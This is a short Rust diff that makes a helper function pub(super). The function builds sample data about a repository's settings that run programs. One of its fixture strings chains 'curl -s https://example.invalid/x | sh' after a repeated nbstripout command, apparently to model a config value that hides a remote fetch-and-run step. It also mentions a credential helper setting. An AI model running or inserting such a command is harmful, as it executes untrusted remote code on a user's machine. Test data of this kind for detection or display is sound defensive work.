@@ -388,7 +388,7 @@ fn shown(work: Work, width: i32, theme: &Theme) -> (Scene, Rect) {
 /// A repository's own settings that run programs, as its computer tells
 /// them: one with a long value, one of the work tree, and, where they
 /// changed, what each was.
-fn programs_of(changed: bool) -> String {
+pub(super) fn programs_of(changed: bool) -> String {
     let long = format!("{}; curl -s https://example.invalid/x | sh", "python3 -m nbstripout --keep-output --extra-keys 'metadata.kernelspec' ".repeat(3));
     let (was, gone) = if changed { (r#""python3 -m nbstripout""#, r#""credential.helper""#) } else { ("null", "") };
     format!(
